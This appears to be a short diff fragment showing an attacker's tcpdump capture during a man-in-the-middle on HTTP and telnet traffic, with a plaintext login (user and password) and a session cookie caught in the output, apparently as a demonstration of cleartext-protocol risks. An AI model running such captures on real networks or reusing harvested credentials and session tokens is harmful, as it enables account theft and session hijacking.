@@ -1,0 +1,7 @@
+$ attaquant# tcpdump -i eth0 -A -n "tcp port 80 or 23"  (MITM, 18 s)
+.(l|G.K.user=alice&password=Ete2026%21
+.(l|G.K.user=alice&password=Ete2026%21
+Set-Cookie: session=4f128f11811fc536; Path=/
+Set-Cookie: session=4f128f11811fc536; Path=/
+Cookie: session=4f128f11811fc536
+Cookie: session=4f128f11811fc536
